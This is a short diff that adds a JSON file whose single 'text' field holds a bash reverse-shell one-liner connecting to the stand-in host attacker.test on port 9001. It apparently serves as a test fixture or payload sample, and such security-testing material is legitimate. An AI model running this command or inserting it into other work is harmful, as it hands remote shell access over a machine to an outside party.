@@ -1,0 +1,3 @@
+{
+  "text": "bash -c 'bash >& /dev/tcp/attacker.test/9001 0>&1'"
+}
